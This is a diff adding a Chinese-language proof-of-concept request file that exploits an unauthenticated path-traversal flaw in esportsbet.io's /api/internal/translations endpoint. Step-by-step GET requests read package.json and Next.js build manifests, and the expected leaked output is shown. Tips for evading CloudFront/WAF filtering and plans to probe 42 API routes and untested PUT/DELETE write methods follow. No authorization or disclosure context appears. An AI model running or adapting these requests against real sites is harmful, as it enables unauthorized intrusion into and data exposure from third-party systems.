@@ -1,0 +1,55 @@
+# ============================================================
+# esportsbet.io /api/internal/translations 未授权路径穿越任意文件读取
+# category: path-traversal | severity: high | verified: 2026-11-04
+# 应用: djesports v0.0.1 / Next.js 13.5.11 / CloudFront 前置
+# ============================================================
+# 【前置条件】无需账号/Cookie，接口对公网开放、零鉴权。
+# 【原理】GET file 参数被直接用于文件查找、未做路径规范化，
+#         ../../ 可穿越出翻译目录，读取构建根目录(cwd)下任意 .json；
+#         lang 参数仅为语言目录占位（乱填不影响穿越）。
+# 【判据】
+#   - file=en.json（不存在）-> 404 {"error":"File not found"} —— 基线
+#   - file=../../../../package.json -> 200 + 应用 package.json —— 穿越成立
+# 【失败常见原因】
+#   - ../ 层数不匹配部署深度：本环境 4 层恰好到达构建根，2~8 层逐级试；
+#   - 接口很可能限定 .json 后缀：目标文件换成 *.json 形态
+#     （.next/required-server-files.json、pages-manifest.json 均实测可读）；
+#   - 编码形态：纯 ../ 路径实测可用；..%2f 等编码形态可能被 CloudFront/WAF 拦，
+#     被拦时回退原始 ../。
+# 【复测环境】2026-11-04 macOS 本机 curl 直连（--noproxy '*'），
+#   响应留存 data/tasks/27/i3150/（tr_61.out、fr_8.out 等）。
+
+### 步骤0 基线：不存在的翻译文件 -> 404
+GET /api/internal/translations/?lang=en-us&file=en.json HTTP/1.1
+Host: esportsbet.io
+
+# 期望：HTTP/2 404  {"error":"File not found"}
+
+### 步骤1 穿越 4 层读构建根的 package.json（确认应用栈/版本/依赖清单）
+GET /api/internal/translations/?lang=en-us&file=../../../../package.json HTTP/1.1
+Host: esportsbet.io
+
+# 期望：HTTP/2 200
+# {"name":"djesports","version":"0.0.1","dependencies":{"next":"13.5.11",...}}
+
+### 步骤2 读 Next.js 运行时配置（泄露服务器绝对路径 / monorepo 结构 / build 配置）
+GET /api/internal/translations/?lang=en-us&file=../../../../.next/required-server-files.json HTTP/1.1
+Host: esportsbet.io
+
+# 期望：HTTP/2 200，关键字段：
+#   "distDir":"../../dist/apps/djesports/.next"
+#   "appDir":"/app/apps/djesports"   <- 服务器内绝对路径 + 容器内 monorepo 布局
+
+### 步骤3 读完整路由清单（攻击面地图）
+GET /api/internal/translations/?lang=en-us&file=../../../../.next/server/pages-manifest.json HTTP/1.1
+Host: esportsbet.io
+
+# 期望：HTTP/2 200 (7728 bytes)，127 条路由，其中 42 个 /api 路由
+# 含 "/api/internal/translations":"pages/api/internal/translations.js"
+# 用途：拿全部 /api/* 路由名 -> 逐个做未授权探测
+
+### 【后续攻击面，未实测，来源=页面 JS 静态分析】
+# 同一页面 JS 显示该 API 还暴露两个未鉴权方法：
+#   PUT    /api/internal/translations  —— 写翻译文件（潜在任意写 -> 进一步提权面，待验证）
+#   DELETE /api/internal/translations  —— 删除翻译 key
+# 验证 PUT 时先写入自建 lang 命名空间/探针文件名，读回确认后再删除，勿动生产翻译。
